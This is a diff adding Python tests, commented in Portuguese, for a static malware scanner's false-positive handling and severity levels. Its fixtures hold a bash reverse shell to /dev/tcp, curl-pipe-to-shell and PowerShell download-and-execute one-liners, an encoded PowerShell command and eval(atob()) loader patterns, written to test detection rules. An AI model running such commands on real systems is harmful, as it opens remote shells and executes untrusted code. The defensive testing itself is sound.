@@ -423,3 +423,95 @@ def test_regra_de_familia_nao_e_rebaixada_em_texto(tmp_path):
     got = [a for a in StaticScanner(extra_rule_dirs=[str(regras)]).scan_file(f)
            if a.rule == "yara.Familia_X"]
     assert got and got[0].severity == Severity.CRITICAL
+
+
+
+# ------------------------------------------- falsos positivos: EICAR citado, .db, front matter, JS minificado
+PS_CODIFICADO = "powershell.exe -NoP -enc " + "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi" + "\n"
+PS_DOWNLOAD = "IEX (New-Object Net.WebClient).DownloadString('http://x/a.ps1')\n"
+
+
+def test_eicar_citado_em_codigo_de_teste_nao_dispara(tmp_path, scanner):
+    # backup sem extensao (ex.: file-history do Claude Code) de um teste que escreve o EICAR
+    f = tmp_path / "e4b3b28952333305@v1"
+    f.write_text(f"def test_eicar(tmp_path):\n    (tmp_path / 'e.com').write_text(r'{EICAR}')\n" + "# x\n" * 300)
+    assert "yara.EICAR_Test_File" not in rules_of(scanner.scan_file(f))
+
+
+@pytest.mark.parametrize("nome, conteudo", [
+    ("eicar.com", EICAR.encode()),
+    ("eicar_nl.txt", EICAR.encode() + b"\r\n"),
+    ("sem_extensao", b"\xef\xbb\xbf" + EICAR.encode()),   # com BOM UTF-8
+])
+def test_eicar_solto_continua_detectado(tmp_path, scanner, nome, conteudo):
+    # em memoria: o antivirus do Windows apaga um EICAR gravado em disco
+    assert "yara.EICAR_Test_File" in rules_of(scanner.scan_bytes(tmp_path / nome, conteudo))
+
+
+@pytest.mark.parametrize("ext", [".db", ".sqlite"])
+def test_banco_de_sessao_com_powershell_nao_passa_de_medium(tmp_path, scanner, ext):
+    f = tmp_path / f"sessao{ext}"
+    f.write_bytes(b"SQLite format 3\x00" + (PS_CODIFICADO + PS_DOWNLOAD).encode())
+    alerts = [a for a in scanner.scan_file(f) if a.rule == "yara.PS_Encoded_Or_Download_Exec"]
+    assert alerts and max(a.severity for a in alerts) <= Severity.MEDIUM
+
+
+def test_powershell_codificado_em_script_continua_high(tmp_path, scanner):
+    f = tmp_path / "run.ps1"
+    f.write_text(PS_CODIFICADO + PS_DOWNLOAD)
+    got = [a for a in scanner.scan_file(f) if a.rule == "yara.PS_Encoded_Or_Download_Exec"]
+    assert got and got[0].severity == Severity.HIGH
+
+
+def test_definicao_de_agente_de_seguranca_nao_passa_de_medium(tmp_path, scanner):
+    # container-breakout.md / payload-crafter.md: front matter de agente + exemplos de ataque
+    f = tmp_path / "container-breakout.md"
+    f.write_text(
+        "---\nname: container-breakout\ndescription: Agente de pentest para escape de containers\n"
+        "tools: Bash, Read, Write\n---\n# Container breakout\n\n```bash\n"
+        "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\ncurl http://x/a.sh | sh\n```\n\n```powershell\n"
+        + PS_CODIFICADO + PS_DOWNLOAD + "```\n")
+    alerts = scanner.scan_file(f)
+    assert {"yara.Reverse_Shell_Patterns", "yara.PS_Encoded_Or_Download_Exec"} <= rules_of(alerts)
+    assert max(a.severity for a in alerts) <= Severity.MEDIUM
+
+
+def _js_minificado(extra=""):
+    # uma linha enorme, `function(` em abundancia e `fromCharCode`, como em bundles de extensao
+    corpo = "var a=function(b){return String.fromCharCode(b)};" * 60
+    return f"(function(){{{corpo}{extra}}})();\n"
+
+
+def test_js_minificado_com_imagem_embutida_nao_e_ofuscado(tmp_path, scanner):
+    img = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "content-script-combo.js"
+    f.write_text(_js_minificado(f"var css=\"background:url(data:image/png;base64,{img})\";eval('1');"))
+    assert "heur.obfuscated_script" not in rules_of(scanner.scan_file(f))
+
+
+def test_function_minusculo_nao_e_execucao_dinamica(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "bundle.js"
+    f.write_text(_js_minificado(f"var d=\"{blob}\";"))
+    assert "heur.obfuscated_script" not in rules_of(scanner.scan_file(f))
+
+
+def test_js_ofuscado_de_verdade_continua_detectado(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader.js"
+    f.write_text(_js_minificado(f"var d=\"{blob}\";eval(atob(d));"))
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
+
+
+def test_js_com_payload_em_data_uri_de_script_continua_detectado(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader2.js"
+    f.write_text(_js_minificado(f"var d=\"data:text/javascript;base64,{blob}\";eval(atob(d.split(',')[1]));"))
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
+
+
+def test_new_function_com_f_maiuscula_ainda_conta_como_execucao(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader3.js"
+    f.write_text(f"var d=\"{blob}\";var x=atob(d);new Function(x)();\n")
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
